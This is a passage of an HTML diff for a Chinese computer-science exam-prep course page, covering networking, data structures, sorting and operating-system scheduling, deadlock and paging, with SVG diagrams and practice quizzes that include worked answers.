+            <li><strong>HTTP/2.0</strong>：<strong>二进制分帧 + 多路复用</strong>（1 条 TCP 连接同时并发收发多个请求交错传输）+ HPACK 头部压缩 → 解决了 HTTP 队头阻塞，但底层还是 TCP，只要 1 个 TCP 包丢了，整条连接里所有并发流全卡住等待重传 → <strong>仍存在 TCP 传输层队头阻塞！</strong></li>
+            <li><strong>HTTP/3.0（QUIC）</strong>：底层抛弃 TCP 改用 <strong>UDP + QUIC</strong>，各逻辑流独立重传互不阻塞，支持 0-RTT/1-RTT 极速握手和切 Wi-Fi/5G 连接迁移不断线！</li>
+          </ul>
+        </li>
+      </ul>
+
+      <!-- Lesson 1 Quiz -->
+      <div class="quiz-box">
+        <div class="quiz-box-title"><span>📝 第 1 课随堂自测（计算机网络）</span><span>4 题</span></div>
+        <div class="q-item" data-qid="c1q1" data-ans="C">
+          <div class="q-stem">1. 某主机 IP 为 <code>192.168.5.75/26</code>，其所在子网的广播地址与可用主机数分别是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 192.168.5.255，64台</button>
+            <button class="q-opt" data-val="B">B. 192.168.5.128，62台</button>
+            <button class="q-opt" data-val="C">C. 192.168.5.127，62台</button>
+            <button class="q-opt" data-val="D">D. 192.168.5.126，60台</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 C。</strong><code>/26</code> 借 2 位，掩码 <code>.192</code>，步长 <code>256-192=64</code>，子网区间为 <code>[0,63], [64,127], [128,191]...</code>；<code>75</code> 落在 <code>[64, 127]</code>，故广播地址为 <code>.127</code>，可用主机数 = <code>2<sup>6</sup> - 2 = 62</code>。</div>
+        </div>
+        <div class="q-item" data-qid="c1q2" data-ans="B">
+          <div class="q-stem">2. TCP 连接当前 <code>cwnd = 20</code>、<code>ssthresh = 16</code>，此时发送方连续收到 3 个冗余 ACK（未超时），执行快恢复后 <code>ssthresh</code> 和 <code>cwnd</code> 变为？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. ssthresh = 10, cwnd = 1</button>
+            <button class="q-opt" data-val="B">B. ssthresh = 10, cwnd = 10</button>
+            <button class="q-opt" data-val="C">C. ssthresh = 8, cwnd = 8</button>
+            <button class="q-opt" data-val="D">D. ssthresh = 16, cwnd = 21</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 B。</strong>3 个重复 ACK 触发快重传与快恢复（轻度拥塞），新门限 <code>ssthresh = 当前cwnd/2 = 20/2 = 10</code>，且 <code>cwnd</code> 直接置为新门限 <code>10</code>（只有“超时”才把 cwnd 打回 1！）。</div>
+        </div>
+        <div class="q-item" data-qid="c1q3" data-ans="A">
+          <div class="q-stem">3. 主机 A（<code>192.168.1.2/24</code>）访问跨网段服务器 B（<code>10.0.0.5</code>），数据包在离开主机 A 所在局域网的以太网帧中，目的 MAC 地址填的是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 主机 A 所在网段默认网关（路由器接口）的 MAC 地址</button>
+            <button class="q-opt" data-val="B">B. 服务器 B 的真实 MAC 地址</button>
+            <button class="q-opt" data-val="C">C. 全 1 广播地址 FF-FF-FF-FF-FF-FF</button>
+            <button class="q-opt" data-val="D">D. 二层交换机的 MAC 地址</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 A。</strong>跨网段转发时，源/目的 IP 填 A 和 B，但链路层帧的目的 MAC 永远填<strong>下一跳路由器（默认网关）接口的 MAC</strong>！</div>
+        </div>
+        <div class="q-item" data-qid="c1q4" data-ans="D">
+          <div class="q-stem">4. 路由协议 RIP、OSPF、BGP 在传输层/网络层的封装方式依次是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. TCP、UDP、IP</button>
+            <button class="q-opt" data-val="B">B. IP、UDP、TCP</button>
+            <button class="q-opt" data-val="C">C. UDP、TCP、IP</button>
+            <button class="q-opt" data-val="D">D. UDP（520）、直接封装在 IP 中、TCP（179）</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 D。</strong>必背经典考点：RIP 基于 UDP(520)，OSPF 直接封装在 IP 数据报中，BGP（外部网关协议）基于可靠连接 TCP(179)。</div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ======================== LESSON 2: DATA STRUCTURES ======================== -->
+    <section class="lesson" id="lesson-2">
+      <div class="lesson-header">
+        <div>
+          <h2>第 2 课：数据结构与算法深度精讲（二叉树、哈夫曼、图论与八大排序）</h2>
+          <span class="lesson-sub">2027 考纲明确重点：遍历还原、排序复杂度与稳定性！</span>
+        </div>
+        <button class="done-btn" data-lesson="lesson-2" onclick="toggleLesson('lesson-2')">标记学完</button>
+      </div>
+
+      <h3 id="c2-stack">2.1 栈与循环队列核心推导</h3>
+      <ul>
+        <li><strong>出栈序列合法性「秒判铁律」</strong>：按 <code>1, 2, 3, 4, 5</code> 顺序入栈，怎么判断 <code>4, 5, 3, 1, 2</code> 合不合法？
+          <br>👉 盯住每个数后面<strong>所有比它小的数</strong>：必须<strong>严格递减</strong>！这里 <code>3</code> 后面比它小的有 <code>1, 2</code>（升序了！说明 1 比 2 先出，但 2 压在 1 上面，绝不可能！→ <strong>非法</strong>）。</li>
+        <li><strong>循环队列为什么常牺牲 1 个数组槽位？</strong> 如果 <code>front == rear</code> 既表示队空又表示队满，程序分不清！所以约定“留 1 个空位不存数据”，用 <strong><code>(rear + 1) % M == front</code></strong> 表示队满，队列当前元素个数恒为 <strong><code>(rear - front + M) % M</code></strong>（加 <code>M</code> 是为了防止 <code>rear &lt; front</code> 算出负数！）。</li>
+      </ul>
+
+      <h3 id="c2-tree">2.2 彻底搞懂二叉树公式、遍历还原与哈夫曼树（SVG 图解！）</h3>
+      <div class="box box-good">
+        <div class="box-title">💡 10 秒推导为什么任何二叉树都有 <code>n<sub>0</sub> = n<sub>2</sub> + 1</code>（再也不用死背！）</div>
+        <p style="margin-bottom:0">数一棵二叉树的总边数（树枝数），用两种方法数必然相等：
+        <br>• <strong>从下往上看</strong>：除了根节点，每个节点头顶都连着恰好 1 条边 → 总边数 = <code>N - 1 = n<sub>0</sub> + n<sub>1</sub> + n<sub>2</sub> - 1</code>；
+        <br>• <strong>从上往下看</strong>：度为 1 的节点往下伸出 1 条边，度为 2 的伸出 2 条边 → 总边数 = <code>n<sub>1</sub> + 2n<sub>2</sub></code>；
+        <br>两边划等号：<code>n<sub>0</sub> + n<sub>1</sub> + n<sub>2</sub> - 1 = n<sub>1</sub> + 2n<sub>2</sub></code> → 消掉 <code>n<sub>1</sub></code> 立刻得出 <strong><code>n<sub>0</sub> = n<sub>2</sub> + 1</code></strong>！</p>
+      </div>
+
+      <div class="svg-wrap">
+        <svg viewBox="0 0 760 215" width="740" xmlns="http://www.w3.org/2000/svg" font-family="-apple-system,PingFang SC,Microsoft YaHei,sans-serif">
+          <!-- Left: Binary Tree Reconstruction -->
+          <rect x="10" y="10" width="356" height="195" rx="10" fill="#eff6ff" stroke="#93c5fd"/>
+          <text x="188" y="32" text-anchor="middle" font-size="12.5" font-weight="700" fill="#1e40af">① 前序 [A B D E C F] + 中序 [D B E A F C]</text>
+          <line x1="188" y1="62" x2="118" y2="108" stroke="#2563eb" stroke-width="2"/>
+          <line x1="188" y1="62" x2="258" y2="108" stroke="#2563eb" stroke-width="2"/>
+          <line x1="118" y1="108" x2="78" y2="158" stroke="#2563eb" stroke-width="2"/>
+          <line x1="118" y1="108" x2="158" y2="158" stroke="#2563eb" stroke-width="2"/>
+          <line x1="258" y1="108" x2="222" y2="158" stroke="#2563eb" stroke-width="2"/>
+          <circle cx="188" cy="62" r="16" fill="#2563eb"/><text x="188" y="67" text-anchor="middle" font-size="13" font-weight="700" fill="#fff">A</text>
+          <circle cx="118" cy="108" r="15" fill="#fff" stroke="#2563eb" stroke-width="2"/><text x="118" y="113" text-anchor="middle" font-size="12.5" font-weight="700" fill="#1e3a8a">B</text>
+          <circle cx="258" cy="108" r="15" fill="#fff" stroke="#2563eb" stroke-width="2"/><text x="258" y="113" text-anchor="middle" font-size="12.5" font-weight="700" fill="#1e3a8a">C</text>
+          <circle cx="78" cy="158" r="14" fill="#dbeafe" stroke="#2563eb"/><text x="78" y="163" text-anchor="middle" font-size="12" font-weight="700" fill="#1e3a8a">D</text>
+          <circle cx="158" cy="158" r="14" fill="#dbeafe" stroke="#2563eb"/><text x="158" y="163" text-anchor="middle" font-size="12" font-weight="700" fill="#1e3a8a">E</text>
+          <circle cx="222" cy="158" r="14" fill="#dbeafe" stroke="#2563eb"/><text x="222" y="163" text-anchor="middle" font-size="12" font-weight="700" fill="#1e3a8a">F</text>
+          <text x="188" y="194" text-anchor="middle" font-size="11.5" font-weight="700" fill="#047857">后序(左右根) = D E B F C A</text>
+
+          <!-- Right: Huffman Tree -->
+          <rect x="386" y="10" width="364" height="195" rx="10" fill="#ecfdf5" stroke="#6ee7b7"/>
+          <text x="568" y="32" text-anchor="middle" font-size="12.5" font-weight="700" fill="#065f46">② 哈夫曼树：权值 {2, 3, 5, 7, 8}（每次合并最小俩！）</text>
+          <line x1="568" y1="56" x2="495" y2="96" stroke="#059669" stroke-width="2"/>
+          <line x1="568" y1="56" x2="642" y2="96" stroke="#059669" stroke-width="2"/>
+          <line x1="495" y1="96" x2="452" y2="136" stroke="#059669" stroke-width="1.8"/>
+          <line x1="495" y1="96" x2="538" y2="136" stroke="#059669" stroke-width="1.8"/>
+          <line x1="452" y1="136" x2="424" y2="174" stroke="#059669" stroke-width="1.6"/>
+          <line x1="452" y1="136" x2="480" y2="174" stroke="#059669" stroke-width="1.6"/>
+          <line x1="642" y1="96" x2="606" y2="136" stroke="#059669" stroke-width="1.8"/>
+          <line x1="642" y1="96" x2="678" y2="136" stroke="#059669" stroke-width="1.8"/>
+
+          <circle cx="568" cy="56" r="14" fill="#059669"/><text x="568" y="60" text-anchor="middle" font-size="11.5" font-weight="700" fill="#fff">25</text>
+          <circle cx="495" cy="96" r="14" fill="#059669"/><text x="495" y="100" text-anchor="middle" font-size="11.5" font-weight="700" fill="#fff">10</text>
+          <circle cx="642" cy="96" r="14" fill="#059669"/><text x="642" y="100" text-anchor="middle" font-size="11.5" font-weight="700" fill="#fff">15</text>
+          <circle cx="452" cy="136" r="13" fill="#10b981"/><text x="452" y="140" text-anchor="middle" font-size="11" font-weight="700" fill="#fff">5</text>
+          <rect x="524" y="123" width="28" height="24" rx="5" fill="#fff" stroke="#059669" stroke-width="1.6"/><text x="538" y="139" text-anchor="middle" font-size="11.5" font-weight="700">5</text>
+          <rect x="592" y="123" width="28" height="24" rx="5" fill="#fff" stroke="#059669" stroke-width="1.6"/><text x="606" y="139" text-anchor="middle" font-size="11.5" font-weight="700">7</text>
+          <rect x="664" y="123" width="28" height="24" rx="5" fill="#fff" stroke="#059669" stroke-width="1.6"/><text x="678" y="139" text-anchor="middle" font-size="11.5" font-weight="700">8</text>
+          <rect x="410" y="162" width="26" height="22" rx="5" fill="#fff" stroke="#059669" stroke-width="1.6"/><text x="423" y="177" text-anchor="middle" font-size="11" font-weight="700">2</text>
+          <rect x="467" y="162" width="26" height="22" rx="5" fill="#fff" stroke="#059669" stroke-width="1.6"/><text x="480" y="177" text-anchor="middle" font-size="11" font-weight="700">3</text>
+          <text x="615" y="192" text-anchor="middle" font-size="11" font-weight="700" fill="#047857">WPL = 绿圆之和 = 5+10+15+25 = 55</text>
+        </svg>
+        <div class="svg-caption">图 2-1：左图为前序+中序还原二叉树；右图为哈夫曼树（WPL 速算 = 所有绿色非叶节点之和！）</div>
+      </div>
+
+      <ul>
+        <li><strong>为什么工程（Java HashMap / Linux epoll / CFS）偏爱红黑树而不是 AVL 树？</strong> AVL 要求左右高度差严格 ≤ 1（查询极致快，但每次插入/删除稍微倾斜就频繁旋转调平）；红黑树放宽为“最长路径 ≤ 2×最短路径”，<strong>插入删除最多只需 2~3 次旋转</strong>，综合读写性能更胜一筹！</li>
+      </ul>
+
+      <h3 id="c2-graph">2.3 图论四大经典算法直觉（为什么 Dijkstra 怕负权边？）</h3>
+      <div class="grid-2">
+        <div class="card">
+          <h4>🌲 最小生成树（用最低成本把所有点连起来）</h4>
+          <ul>
+            <li><strong>Prim（加点法，O(V²)）</strong>：像病毒蔓延，每次找离已占领区域最近的新点拉进来 → 边多点少（<strong>稠密图</strong>）最优。</li>
+            <li><strong>Kruskal（加边法，O(E log E)）</strong>：把所有边按权重从小到大排序，依次选最短边，用<strong>并查集</strong>判断如果不成环就加入 → 边少点多（<strong>稀疏图</strong>）最优。</li>
+          </ul>
+        </div>
+        <div class="card">
+          <h4>🗺️ 最短路径（为什么 Dijkstra 不能有负权边？）</h4>
+          <p><strong>Dijkstra</strong> 每次贪心锁定当前距离起点最近的点 <code>u</code>，认为“不可能再有更短的路绕到 u 了”——但如果后面出现一条<strong>负权边</strong>，绕一大圈回来总距离反而变小，已经锁死的 <code>u</code> 不会再更新，答案就错了！含负权边（无负环）全源最短路径需用动态规划 <strong>Floyd（O(V³)）</strong>。</p>
+        </div>
+      </div>
+
+      <h3 id="c2-sort">2.4 八大内部排序：从原理彻底搞懂复杂度与稳定性（★★★ 考纲头号必背！）</h3>
+      <div class="box box-analogy">
+        <div class="box-title">💡 什么是排序的「稳定性」？（金融实战一秒悟透！）</div>
+        <p style="margin-bottom:0">假设成交表已经按<strong>时间先后</strong>排好：<code>(9:01, USD)</code>、<code>(9:02, EUR)</code>、<code>(9:03, USD)</code>。现在再按<strong>币种</strong>排序：如果排完后两个 USD 依然保持 <code>9:01 在 9:03 前面</code>（相等元素的相对前后顺序没被打乱），就叫<strong>稳定排序</strong>；如果把 9:03 换到了 9:01 前面，就叫<strong>不稳定</strong>！</p>
+      </div>
+      <ul>
+        <li><strong>为什么快速排序平均 O(n log n) 却在“初始已有序”时暴跌到最坏 O(n²)？</strong> 如果每次都傻傻选第一个元素当枢轴（Pivot），面对 <code>[1, 2, 3, 4, 5]</code>，每次切完左半边全是空的、右半边剩 n-1 个，递归树从平衡二叉树退化成一条长为 n 的斜线！<strong>工程解法</strong>：随机选枢轴或“三数取中”！</li>
+        <li><strong>面试高频：从 1 亿条交易里找金额最大的 Top 100，为什么用「大小为 100 的小根堆」而不是大根堆？</strong> 维护一个只装 100 个数的<strong>小根堆</strong>，堆顶永远是这 100 个里的“守门员（最小值）”。后面每来一条新交易，比守门员大就踢掉守门员换它进堆并 O(log 100) 调整，总时间仅 <strong>O(n log k)</strong>、内存仅占 100 个数！</li>
+        <li><strong>稳定性必背口诀：「情绪不稳定，快些选一堆」</strong> → <strong>快（快排）、些（希尔）、选（简单选择）、一堆（堆排）不稳定</strong>；其余（直接插入、冒泡、归并、基数）全稳定！</li>
+      </ul>
+      <div class="table-wrap">
+        <table>
+          <thead><tr><th>排序算法</th><th>最好</th><th>平均</th><th>最坏</th><th>空间</th><th>稳定性</th><th>一句话本质特征</th></tr></thead>
+          <tbody>
+            <tr><td><strong>直接插入</strong></td><td><strong>O(n)</strong></td><td>O(n²)</td><td>O(n²)</td><td>O(1)</td><td style="color:var(--emerald);font-weight:700">稳定</td><td>抓扑克牌理牌；<strong>基本有序时最快</strong></td></tr>
+            <tr><td><strong>希尔排序</strong></td><td>—</td><td>~O(n<sup>1.3</sup>)</td><td>O(n²)</td><td>O(1)</td><td style="color:var(--crimson)">不稳定</td><td>按步长分组插排，长距离跳跃交换打破稳定性</td></tr>
+            <tr><td><strong>冒泡排序</strong></td><td><strong>O(n)</strong></td><td>O(n²)</td><td>O(n²)</td><td>O(1)</td><td style="color:var(--emerald);font-weight:700">稳定</td><td>相邻两两比对，每趟必把 1 个最值冒到终点</td></tr>
+            <tr class="hl-row"><td><strong>快速排序</strong></td><td>O(n log n)</td><td><strong>O(n log n)</strong></td><td style="color:var(--crimson);font-weight:700">O(n²)</td><td>O(log n)~O(n)</td><td style="color:var(--crimson)">不稳定</td><td><strong>平均最快！</strong>每趟确定枢轴最终位置；有序退化 O(n²)</td></tr>
+            <tr><td><strong>简单选择</strong></td><td>O(n²)</td><td>O(n²)</td><td>O(n²)</td><td>O(1)</td><td style="color:var(--crimson)">不稳定</td><td><strong>比较次数恒为 n(n-1)/2，与初始序列无关</strong></td></tr>
+            <tr><td><strong>堆排序</strong></td><td>O(n log n)</td><td>O(n log n)</td><td><strong>O(n log n)</strong></td><td><strong>O(1)</strong></td><td style="color:var(--crimson)">不稳定</td><td>建堆 O(n)，最坏稳定在 O(n log n) 且原地 O(1) 空间</td></tr>
+            <tr class="hl-row"><td><strong>归并排序</strong></td><td>O(n log n)</td><td>O(n log n)</td><td><strong>O(n log n)</strong></td><td>O(n)</td><td style="color:var(--emerald);font-weight:700">稳定</td><td><strong>唯一“最坏 O(n log n) + 稳定”</strong>的比较排序，适合外排</td></tr>
+            <tr><td><strong>基数排序</strong></td><td>O(d(n+r))</td><td>O(d(n+r))</td><td>O(d(n+r))</td><td>O(r)</td><td style="color:var(--emerald);font-weight:700">稳定</td><td>非比较排序，按个/十/百位依次分配收集</td></tr>
+          </tbody>
+        </table>
+      </div>
+
+      <!-- Lesson 2 Quiz -->
+      <div class="quiz-box">
+        <div class="quiz-box-title"><span>📝 第 2 课随堂自测（数据结构与算法）</span><span>4 题</span></div>
+        <div class="q-item" data-qid="c2q1" data-ans="B">
+          <div class="q-stem">1. 一棵完全二叉树共有 700 个节点，则该二叉树中叶子节点数（n<sub>0</sub>）和度为 1 的节点数（n<sub>1</sub>）分别是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 350, 0</button>
+            <button class="q-opt" data-val="B">B. 350, 1</button>
+            <button class="q-opt" data-val="C">C. 349, 1</button>
+            <button class="q-opt" data-val="D">D. 351, 0</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 B。</strong>完全二叉树节点总数为偶数时必有 <code>n<sub>1</sub> = 1</code>；由 <code>n<sub>0</sub> + 1 + (n<sub>0</sub> - 1) = 700</code> 得 <code>2n<sub>0</sub> = 700 → n<sub>0</sub> = 350</code>！</div>
+        </div>
+        <div class="q-item" data-qid="c2q2" data-ans="C">
+          <div class="q-stem">2. 已知某二叉树的中序遍历为 <code>C B D A E</code>，后序遍历为 <code>C D B E A</code>，则其前序遍历为？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. A B D C E</button>
+            <button class="q-opt" data-val="B">B. A C B D E</button>
+            <button class="q-opt" data-val="C">C. A B C D E</button>
+            <button class="q-opt" data-val="D">D. A E B C D</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 C。</strong>后序最后是根 <code>A</code> → 中序切左 <code>C B D</code>、右 <code>E</code>；左子树后序 <code>C D B</code> 故根为 <code>B</code>（左 C 右 D）；前序（根左右）= <code>A B C D E</code>。</div>
+        </div>
+        <div class="q-item" data-qid="c2q3" data-ans="D">
+          <div class="q-stem">3. 若待排序数据<strong>已经基本有序</strong>，以下哪种排序算法性能最好、时间复杂度接近 O(n)？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 常规快速排序</button>
+            <button class="q-opt" data-val="B">B. 简单选择排序</button>
+            <button class="q-opt" data-val="C">C. 堆排序</button>
+            <button class="q-opt" data-val="D">D. 直接插入排序</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 D。</strong>基本有序时，直接插入排序每张新牌只需和前面比 1 次就不动，达最好复杂度 O(n)；常规快排遇有序反而退化到最坏 O(n²)！</div>
+        </div>
+        <div class="q-item" data-qid="c2q4" data-ans="A">
+          <div class="q-stem">4. 下列排序算法中，<strong>全部都是稳定排序</strong>的一组是？</div>
+          <div class="q-opts">
+            <button class="q-opt" data-val="A">A. 直接插入排序、冒泡排序、归并排序、基数排序</button>
+            <button class="q-opt" data-val="B">B. 快速排序、归并排序、冒泡排序</button>
+            <button class="q-opt" data-val="C">C. 希尔排序、堆排序、简单选择排序</button>
+            <button class="q-opt" data-val="D">D. 直接插入排序、堆排序、归并排序</button>
+          </div>
+          <div class="q-exp"><strong>解析：选 A。</strong>口诀「快些选一堆」不稳定（快排、希尔、选择、堆排），排除 BCD 即得 A！</div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ======================== LESSON 3: OPERATING SYSTEMS ======================== -->
+    <section class="lesson" id="lesson-3">
+      <div class="lesson-header">
+        <div>
+          <h2>第 3 课：操作系统深度精讲（进程调度、PV、死锁与虚拟内存）</h2>
+          <span class="lesson-sub">2027 考纲明确重点：进程调度、死锁与内存管理！</span>
+        </div>
+        <button class="done-btn" data-lesson="lesson-3" onclick="toggleLesson('lesson-3')">标记学完</button>
+      </div>
+
+      <h3 id="c3-proc">3.1 进程五态转换（SVG）与 CPU 调度完整手算对比</h3>
+      <div class="svg-wrap">
+        <svg viewBox="0 0 740 165" width="720" xmlns="http://www.w3.org/2000/svg" font-family="-apple-system,PingFang SC,Microsoft YaHei,sans-serif">
+          <defs>
+            <marker id="ao" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+              <path d="M 0 1 L 10 5 L 0 9 z" fill="#2563eb"/>
+            </marker>
+            <marker id="aor" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+              <path d="M 0 1 L 10 5 L 0 9 z" fill="#dc2626"/>
+            </marker>
+          </defs>
+          <rect x="14" y="24" width="84" height="42" rx="8" fill="#f1f5f9" stroke="#64748b"/><text x="56" y="50" text-anchor="middle" font-size="12.5" font-weight="700" fill="#334155">新建态</text>
+          <rect x="152" y="24" width="110" height="42" rx="8" fill="#eff6ff" stroke="#2563eb" stroke-width="1.8"/><text x="207" y="50" text-anchor="middle" font-size="13" font-weight="700" fill="#1e40af">就绪态 Ready</text>
+          <rect x="372" y="24" width="122" height="42" rx="8" fill="#ecfdf5" stroke="#059669" stroke-width="1.8"/><text x="433" y="50" text-anchor="middle" font-size="13" font-weight="700" fill="#065f46">运行态 Running</text>
+          <rect x="610" y="24" width="90" height="42" rx="8" fill="#f1f5f9" stroke="#64748b"/><text x="655" y="50" text-anchor="middle" font-size="12.5" font-weight="700" fill="#334155">终止态</text>
+          <rect x="262" y="112" width="136" height="42" rx="8" fill="#fef2f2" stroke="#dc2626" stroke-width="1.8"/><text x="330" y="138" text-anchor="middle" font-size="13" font-weight="700" fill="#991b1b">阻塞态 Blocked</text>
+
+          <line x1="98" y1="45" x2="148" y2="45" stroke="#2563eb" stroke-width="1.8" marker-end="url(#ao)"/>
+          <path d="M 262 35 Q 317 12 368 35" fill="none" stroke="#2563eb" stroke-width="1.8" marker-end="url(#ao)"/>
+          <text x="317" y="16" text-anchor="middle" font-size="10.5" font-weight="700" fill="#1d4ed8">调度器分配CPU</text>
+          <path d="M 372 56 Q 317 78 266 56" fill="none" stroke="#2563eb" stroke-width="1.8" marker-end="url(#ao)"/>
+          <text x="317" y="80" text-anchor="middle" font-size="10.5" fill="#475569">时间片用完 / 被抢占</text>
+          <line x1="494" y1="45" x2="606" y2="45" stroke="#2563eb" stroke-width="1.8" marker-end="url(#ao)"/>
+          <path d="M 433 66 Q 433 130 402 133" fill="none" stroke="#dc2626" stroke-width="1.8" marker-end="url(#aor)"/>
+          <text x="488" y="115" text-anchor="middle" font-size="10.5" font-weight="700" fill="#b91c1c">等待I/O或锁</text>
+          <path d="M 262 133 Q 207 133 207 70" fill="none" stroke="#2563eb" stroke-width="1.8" marker-end="url(#ao)"/>
+          <text x="150" y="115" text-anchor="middle" font-size="10.5" font-weight="700" fill="#1d4ed8">I/O完成唤醒</text>
+        </svg>
+        <div class="svg-caption">图 3-1：铁律 — 阻塞态绝对不能直接跳到运行态！唤醒后必须先回就绪队列排队等 CPU！</div>
+      </div>
+
+      <ul>
+        <li><strong>进程 vs 线程切换为什么差十倍开销？</strong> 进程拥有独立虚拟地址空间，切换进程必须<strong>切换页表并清空 CPU 快表（TLB）</strong>，导致后续大量内存访问 Cache 失效；同一进程内的线程共享页表，切换只需保存/恢复寄存器和栈指针！</li>
+      </ul>
+
+      <h4>CPU 调度完整手算对比（3 个进程：P1(0到, 耗时8)、P2(1到, 耗时4)、P3(2到, 耗时2)）</h4>
+      <div class="table-wrap">
+        <table>
+          <thead><tr><th>调度算法</th><th>CPU 执行时间轴</th><th>各进程完成时间</th><th>平均周转时间 (完成−到达)</th><th>核心结论</th></tr></thead>
+          <tbody>
+            <tr><td><strong>FCFS（先来先服务）</strong></td><td><code>P1[0-8] → P2[8-12] → P3[12-14]</code></td><td>P1:8, P2:11, P3:12</td><td><code>(8+11+12)/3 = <strong>10.33</strong></code></td><td>短进程 P3 被长进程 P1 拖死（护航效应）</td></tr>
+            <tr class="hl-row"><td><strong>非抢占 SJF（短作业优先）</strong></td><td><code>P1[0-8] → P3[8-10] → P2[10-14]</code></td><td>P1:8, P3:8, P2:13</td><td><code>(8+8+13)/3 = <strong>9.67</strong></code></td><td>8时刻 P2(4) 和 P3(2) 均已到，挑短的 P3 先跑！</td></tr>
+            <tr class="hl-row"><td><strong>抢占 SRTF（最短剩余时间）</strong></td><td><code>P1[0-1]→P2[1-2]→P3[2-4]→P2[4-7]→P1[7-14]</code></td><td>P3:2, P2:6, P1:14</td><td><code>(2+6+14)/3 = <strong>7.33（理论最短！）</strong></code></td><td>平均周转最短，但长作业可能<strong>饥饿</strong></td></tr>
+            <tr><td><strong>时间片轮转 RR (q=2)</strong></td><td><code>P1[0-2]→P2[2-4]→P3[4-6]→P1[6-8]→P2[8-10]→P1[10-14]</code></td><td>P3:4, P2:9, P1:14</td><td><code>(4+9+14)/3 = <strong>9.00</strong></code></td><td><strong>响应最快、公平无饥饿</strong>（分时系统首选）</td></tr>
+          </tbody>
+        </table>
+      </div>
+
+      <h3 id="c3-pv">3.2 PV 操作防死锁真相 &amp; 死锁/银行家算法</h3>
+      <div class="box box-exam">
+        <div class="box-title">⚠️ 亲手推演：为什么生产者-消费者绝不能先 <code>P(mutex)</code> 再 <code>P(empty)</code>？</div>
+        <p style="margin-bottom:0">假设缓冲区（大小 N=5）已经塞满了（<code>empty = 0</code>），互斥锁 <code>mutex = 1</code>：
+        <br>① 如果生产者写反了：先执行 <code>P(mutex)</code>（拿走锁，<code>mutex=0</code>）→ 再执行 <code>P(empty)</code>（变成 -1，<strong>抱着锁睡觉阻塞了！</strong>）；
+        <br>② 消费者进来想取数据腾出空位，一执行 <code>P(mutex)</code> 发现锁被生产者死死抱着，也阻塞了 → <strong>双向永久死锁！</strong>
+        <br>✅ <strong>铁律</strong>：永远<strong>先申请同步资源信号量（<code>P(empty) / P(full)</code>），再申请互斥锁（<code>P(mutex)</code>）</strong>；V 操作顺序无所谓！</p>
+      </div>
+
+      <ul>
+        <li><strong>死锁 4 必要条件</strong>：<strong>互斥、占有并等待（请求保持）、不可剥夺、循环等待</strong>。</li>
+        <li><strong>绝不死锁最少资源数公式（秒杀计算！）</strong>：<code>m</code> 个进程，每个最多需 <code>k</code> 个同类资源 → 极端卡死场景是每人先占了 <code>k-1</code> 个全部等最后 1 个，所以只要再多 1 个资源就必有人能跑完释放！即 <strong><code>R<sub>min</sub> = m × (k - 1) + 1</code></strong>（例：4 进程各需 3 台 → <code>4×2+1 = 9</code> 台）。</li>
+        <li><strong>银行家算法核心判断</strong>：先算需求矩阵 <code>Need = Max - Allocation</code>，拿当前可用向量 <code>Work = Available</code>，循环寻找满足 <code>Need ≤ Work</code> 的进程放行并回收它的 <code>Allocation</code>（<code>Work += Allocation</code>）；能找到让全部进程跑完的<strong>安全序列</strong> → 系统安全（绝不会死锁）！</li>
+      </ul>
+
+      <h3 id="c3-mem">3.3 分页地址转换手算 + 🎮 交互式页面置换（FIFO / LRU / OPT）演示器</h3>
+      <div class="box box-key">
+        <div class="box-title">🧮 分页逻辑地址 → 物理地址 15 秒手算模板</div>
+        <p style="margin-bottom:0">题目：某 32 位系统页面大小 <strong>4 KB</strong>，逻辑地址为十六进制 <code>0x00003A12</code>，查页表知 3 号页对应的物理块号为 <code>9</code>，求物理地址？
+        <br>• <strong>第 1 步</strong>：<code>4 KB = 2<sup>12</sup> B</code> → 页内偏移占低 <strong>12 位</strong>（十六进制每 1 位 = 4 bit，即<strong>低 3 位 <code>A12</code> 是页内偏移，永远照抄不变！</strong>）；
+        <br>• <strong>第 2 步</strong>：剩下的高位 <code>0x00003</code> 是<strong>页号 = 3</strong> → 查页表换为物理块号 <code>9</code>；
+        <br>• <strong>第 3 步</strong>：拼接 → <strong>物理地址 = <code>0x00009A12</code></strong>！
+        <br>• <strong>若启用快表 TLB</strong>（查 TLB 耗时 10ns、访存 100ns、命中率 90%）：有效访问时间 <code>EAT = 0.9×(10+100) + 0.1×(10+100+100) = 99 + 21 = <strong>120 ns</strong></code>（比没快表每次 200ns 快了近一倍！）。</p>
+      </div>
+
+      <!-- Interactive Page Replacement Widget -->
+      <div class="widget" id="page-widget">
+        <div class="widget-head">
+          <div class="widget-title">🎮 交互式页面置换模拟器（3个物理块 · 直观对比缺页次数与淘汰页！）</div>
+          <div class="tab-group">
+            <button class="tab-btn active" data-alg="FIFO">FIFO（先进先出）</button>
+            <button class="tab-btn" data-alg="LRU">LRU（最近最久未用）</button>
+            <button class="tab-btn" data-alg="OPT">OPT（最佳置换）</button>
+            <button class="tab-btn" data-alg="BELADY">⚡ 亲眼看 Belady 异常！</button>
+          </div>
+        </div>
+        <div id="page-desc" style="font-size:13.5px;color:var(--text-2);margin-bottom:10px"></div>
+        <div class="table-wrap" style="margin:0"><table id="page-tbl"></table></div>
+      </div>
+
+      <!-- Lesson 3 Quiz -->
+      <div class="quiz-box">
+        <div class="quiz-box-title"><span>📝 第 3 课随堂自测（操作系统）</span><span>4 题</span></div>
+        <div class="q-item" data-qid="c3q1" data-ans="C">
+          <div class="q-stem">1. 某系统有 5 个进程共享同类资源，每个进程最多需要 4 个资源，为保证系统绝对不发生死锁，至少应配备多少个该资源？</div>
+          <div class="q-opts">
